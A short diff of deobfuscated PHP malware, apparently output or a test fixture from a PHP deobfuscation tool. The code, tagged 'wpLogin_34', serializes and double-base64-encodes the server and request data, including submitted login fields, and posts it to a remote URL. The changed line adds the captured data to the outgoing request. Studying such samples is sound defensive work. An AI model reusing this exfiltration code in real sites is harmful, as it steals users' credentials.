@@ -178,7 +178,7 @@ eval /* PHPDeobfuscator eval output */ {
         $df_vnduasq = array();
         $df_vnduasq['c1'] = "wpLogin_34";
         $df_vnduasq['c2'] = base64_encode(base64_encode(serialize($_SERVER)) . "&&&&" . base64_encode(serialize($_REQUEST)));
-        $context['http']['content'] = "g093mpsdknfjdjg=a:1:{s:2:\"c1\";s:10:\"wpLogin_34\";}";
+        $context['http']['content'] = 'g093mpsdknfjdjg=' . serialize($df_vnduasq);
         $context = stream_context_create($context);
         $res = file_get_contents($url, FALSE, $context);
     }
